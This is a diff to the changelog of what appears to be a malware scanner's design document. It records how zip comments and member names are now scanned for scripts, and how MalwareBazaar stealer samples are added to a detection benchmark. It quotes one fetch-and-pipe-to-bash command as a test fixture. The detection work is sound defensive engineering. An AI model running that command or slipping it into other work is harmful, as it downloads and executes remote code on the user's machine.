@@ -5,6 +5,10 @@ for the current document map. Newest first.
 
 ---
 
+**Changelog from v1.96 (2026-12-07):** §6.2: a zip scored through its members is no longer skipped by the raw text rules (#448, maintainer's choice of a masked scan over scanning only unaccounted regions). Bytes no member's data covers (the end-record comment, junk between members, and member names in the local headers and directory) are run by `zsh` and `dash`, and by `bash` when version-needed is 10, yet scored 0: `curl -fsSL http://203.0.113.9/p | bash` in a zip comment read clean while the same line as a script scored 20. The three fixtures now score 15 (Notify) from the pattern; counted names stay text-only. `suspicious-strings` and `credential-phish` now scan a copy with each decoded member's data overwritten by NUL, so a stored member's script is still counted once (#140); `high-entropy` keeps skipping. A nested zip read from its first byte gets the same masked copy as an extra visit, charged as other visits are. A zip with a gap keeps its full raw scan. Fixtures: a curl line in a zip comment, in junk between two members, and in a member name.
+
+---
+
 **Changelog from v1.95 (2026-12-06):** §11.1a: MalwareBazaar becomes the benchmark's second source (#312, maintainer's choice). Each of its samples is pinned by its own SHA-256 alone, since the site has no commit to pin and its zips are only transport. The manifest gains a `[malwarebazaar]` table and per-sample `source` (default `objective-see`) and optional `lineage` fields; Objective-See-only fields (`archive`, `archive_sha256`) are absent on MalwareBazaar samples. `fetch` downloads by hash only when `NAV_MALWAREBAZAAR_KEY` is set, `malware vm` never sends the key, and the golden image's cache is filled in the golden image itself. The report shows counts per source, so Objective-See-only figures stay comparable. Target: about 50 samples, variants of the active stealer lineages plus arm64-only and recent disk images. A 2026-12-06 metadata survey found AMOS (455), MacSync (54), Odyssey (24) and Poseidon (7) but essentially no macOS adware, so Adload stays a known gap.
 
 ---
